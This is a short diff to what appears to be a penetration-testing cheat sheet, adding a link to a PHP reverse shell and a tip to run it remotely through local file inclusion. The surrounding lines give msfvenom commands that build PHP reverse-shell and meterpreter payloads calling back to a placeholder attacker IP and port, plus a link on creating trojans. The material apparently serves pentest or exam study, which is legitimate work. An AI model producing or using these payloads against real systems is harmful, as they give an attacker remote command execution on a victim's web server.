@@ -12,6 +12,10 @@
 Refs:
 * https://medium.com/@PenTest_duck/offensive-msfvenom-from-generating-shellcode-to-creating-trojans-4be10179bb86
 
+**PHP special reverse shell**
+* https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php
+* To change it and use LFI to remote execute it.
+
 Web:
 * **PHP: `msfvenom -p php/reverse_php LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f raw > shell.php`**
 * (Not allowed) PHP 2: `msfvenom -p php/meterpreter_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f raw > shell.php`
